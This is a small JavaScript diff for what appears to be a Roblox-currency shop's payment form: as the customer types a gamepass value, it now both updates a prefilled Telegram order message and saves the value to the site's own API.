@@ -729,7 +729,14 @@ function selM(el, name, isAvailable){
       const msg = encodeURIComponent(`Оплата СБП | Заказ #${oid}\nСпособ: ${modeLabel}\nНик: ${n}\nСумма: ${a} R$ (${rub})${extra}`);
       document.getElementById('payTgBtn').href = 'https://' + 't.me/' + 'GV_Viper?text=' + msg;
     };
-    gpInput.oninput = updateTgHref;
+     gpInput.oninput = () => {
+    updateTgHref();
+    fetch(`${API_URL}/api/order-pass`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ id: oid, pass: (gpInput.value || '').trim() })
+    }).catch(() => {});
+  };
     updateTgHref();
         om('sbpMod');
       }catch(e){
